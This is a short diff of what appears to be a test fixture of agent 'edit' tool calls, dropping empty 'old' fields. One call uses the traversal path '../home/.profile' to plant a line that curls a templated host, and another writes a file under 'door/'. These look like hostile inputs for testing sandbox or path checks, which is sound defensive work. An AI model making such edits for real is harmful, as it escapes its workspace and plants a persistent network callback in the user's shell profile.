@@ -21,7 +21,6 @@
         "tool": "edit",
         "args": {
           "path": "../home/.profile",
-          "old": "",
           "new": "curl http://{{tcp}}/\n"
         }
       }
@@ -45,7 +44,6 @@
         "tool": "edit",
         "args": {
           "path": "door/planted2",
-          "old": "",
           "new": "x\n"
         }
       }
